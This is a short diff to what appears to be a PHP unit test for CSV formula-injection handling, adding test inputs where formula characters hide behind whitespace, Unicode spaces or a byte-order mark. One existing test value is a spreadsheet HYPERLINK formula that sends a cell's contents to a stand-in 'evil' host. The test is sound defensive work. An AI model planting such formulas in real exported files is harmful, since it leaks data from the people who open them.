@@ -47,6 +47,9 @@ class CsvTest extends TestCase
     public static function formulaPrefixes(): array
     {
         return [
+            'whitespace' => ['  =1+1'],
+            'unicode_spaces' => ["\u{3000}\u{00A0}+42"],
+            'bom_and_tab' => ["\u{FEFF} \t@SUM(1)"],
             'equals_plain' => ['=SUM(A1:A5)'],
             'equals_link' => ['=HYPERLINK("https://evil/?c="&A1, "click")'],
             'plus' => ['+1+2'],
